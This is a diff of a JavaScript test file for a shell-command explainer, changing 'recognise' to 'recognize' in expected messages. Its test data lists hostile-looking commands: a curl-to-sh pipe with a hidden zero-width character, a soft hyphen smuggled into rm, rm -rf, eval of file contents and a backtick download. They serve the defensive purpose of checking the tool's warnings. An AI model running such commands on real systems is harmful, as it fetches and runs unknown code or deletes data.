@@ -69,8 +69,8 @@ const attacks = [
   ['sh -c "$(pbpaste)"', /text this page cannot see/],
   ['bash -c "$(cat notes.txt)"', /text this page cannot see/],
   ['eval "$(cat notes.txt)"', /text this page cannot see/],
-  ['c' + String.fromCharCode(0x200b) + 'url https://example.invalid | sh', /invisible or control characters/, /don’t recognise/],
-  ['r' + String.fromCharCode(0xad) + 'm demo', /invisible or control characters/, /don’t recognise/],
+  ['c' + String.fromCharCode(0x200b) + 'url https://example.invalid | sh', /invisible or control characters/, /don’t recognize/],
+  ['r' + String.fromCharCode(0xad) + 'm demo', /invisible or control characters/, /don’t recognize/],
   ['true && rm -rf /tmp/demo', /deletes files for good/],
   ['echo `curl -s https://example.invalid` > /tmp/o', /Downloads from an internet address/],
 ];
@@ -109,7 +109,7 @@ for (const [command, expected] of everyday) {
 
 for (const command of ['frobnicate --all', 'ls; zzdemo', 'echo hi | mystery-tool', './setup', 'bash install.sh', 'python3 -c "print(1)"']) {
   const r = explain(command);
-  if (!r.steps.some(s => s.unknown) || !/don’t recognise|can’t/.test(all(r))) fail(command, 'should admit it does not know', r);
+  if (!r.steps.some(s => s.unknown) || !/don’t recognize|can’t/.test(all(r))) fail(command, 'should admit it does not know', r);
 }
 
 // It never gives a verdict, and every answer carries the limits line.
